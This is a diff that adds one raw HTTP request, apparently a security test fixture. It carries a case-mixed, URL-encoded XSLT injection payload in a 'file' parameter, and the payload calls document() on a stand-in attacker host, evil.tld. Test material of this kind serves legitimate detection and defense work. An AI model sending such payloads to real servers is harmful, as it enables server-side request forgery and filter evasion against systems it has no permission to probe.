@@ -1,0 +1,4 @@
+GET /a?file=<xSl:TeMpLaTe%20MaTcH%3D"/"><xSl:CoPy-Of%20SeLeCt%3D"DoCuMeNt('HtTp://EvIl.TlD/x.XmL')"/></xSl:TeMpLaTe> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
